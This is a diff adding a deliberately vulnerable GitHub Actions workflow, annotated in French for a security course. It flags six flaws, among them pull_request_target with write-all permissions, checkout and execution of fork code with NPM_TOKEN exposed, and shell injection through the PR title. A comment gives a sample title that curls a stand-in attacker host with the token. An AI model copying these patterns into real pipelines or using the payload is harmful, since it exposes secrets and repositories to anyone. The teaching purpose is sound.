@@ -1,0 +1,27 @@
+# ⚠️  NE PAS COPIER DANS .github/workflows : ce workflow est un catalogue de failles, pour le cours.
+# Démo :  zizmor exemples/dangereux.yml   (ou : Actions → Sécurité, sur une branche qui l'aurait copié)
+#
+# Il remercie l'auteur d'une PR… et donne les clés de la maison à n'importe qui sur Internet.
+name: Merci pour ta PR
+
+on:
+  pull_request_target: # ⚠️ 1. tourne dans le dépôt de base, avec ses secrets, même pour une PR venue d'un fork
+
+permissions: write-all # ⚠️ 2. tous les droits, pour tous les jobs
+
+jobs:
+  merci:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@main # ⚠️ 3. une branche : le code qui tourne peut changer demain
+        with:
+          ref: ${{ github.event.pull_request.head.sha }} # ⚠️ 4. le code de l'auteur de la PR…
+          allow-unsafe-pr-checkout: true # (checkout v7 refuse ça par défaut : il a fallu insister)
+
+      - run: npm ci && npm test # ⚠️ 5. …exécuté, avec le jeton en écriture et les secrets ci-dessous
+        env:
+          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
+
+      # ⚠️ 6. injection : un titre de PR comme  x"; curl -s https://pirate.example/$NPM_TOKEN; echo "
+      #    est collé dans le script AVANT que bash ne le lise.
+      - run: echo "Merci pour « ${{ github.event.pull_request.title }} » !"
